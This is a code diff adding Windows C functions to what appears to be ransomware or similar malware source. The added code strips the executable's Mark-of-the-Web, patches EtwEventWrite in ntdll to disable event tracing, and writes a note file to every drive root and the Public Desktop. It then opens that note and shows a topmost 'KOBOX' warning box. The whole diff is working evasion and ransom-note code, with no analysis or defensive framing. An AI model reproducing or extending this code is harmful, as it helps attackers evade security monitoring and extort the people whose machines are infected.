@@ -335,3 +335,58 @@ void _mark_done() {
     HANDLE h = CreateFileW(d, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_HIDDEN, 0);
     if (h != INVALID_HANDLE_VALUE) CloseHandle(h);
 }
+void _strip_zone() {
+    WCHAR self[1024];
+    if (!GetModuleFileNameW(0, self, 1024)) return;
+    lstrcatW(self, L":Zone.Identifier");
+    DeleteFileW(self);
+}
+
+void _patch_etw() {
+    HMODULE n = GetModuleHandleW(L"ntdll.dll");
+    if (!n) return;
+    BYTE* p = (BYTE*)GetProcAddress(n, "EtwEventWrite");
+    if (!p) return;
+    DWORD o;
+    if (VirtualProtect(p, 1, PAGE_EXECUTE_READWRITE, &o)) {
+        *p = 0xC3;
+        VirtualProtect(p, 1, o, &o);
+    }
+}
+
+static void _write_note(const WCHAR* path, const char* text) {
+    HANDLE h = CreateFileW(path, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0);
+    if (h == INVALID_HANDLE_VALUE) return;
+    DWORD w;
+    WriteFile(h, text, lstrlenA(text), &w, 0);
+    CloseHandle(h);
+}
+
+void _announce(const char* text, const WCHAR* name) {
+    DWORD drv = GetLogicalDrives();
+    for (WCHAR c = L'A'; c <= L'Z'; ++c) {
+        if (drv & 1) {
+            WCHAR root[4];
+            root[0] = c; root[1] = L':'; root[2] = L'\\'; root[3] = 0;
+            if (GetDriveTypeW(root) > 1) {
+                WCHAR p[MAX_PATH];
+                lstrcpyW(p, root);
+                lstrcatW(p, name);
+                _write_note(p, text);
+            }
+        }
+        drv >>= 1;
+    }
+    WCHAR pub[MAX_PATH];
+    if (GetEnvironmentVariableW(L"PUBLIC", pub, MAX_PATH)) {
+        lstrcatW(pub, L"\\Desktop\\");
+        lstrcatW(pub, name);
+        _write_note(pub, text);
+        ShellExecuteW(0, L"open", pub, 0, 0, SW_SHOWNORMAL);
+    }
+    if (WCHAR* w = (WCHAR*)_halloc(16384)) {
+        if (MultiByteToWideChar(CP_UTF8, 0, text, -1, w, 8192))
+            MessageBoxW(0, w, L"KOBOX", MB_ICONWARNING | MB_TOPMOST | MB_SETFOREGROUND);
+        _hfree(w);
+    }
+}
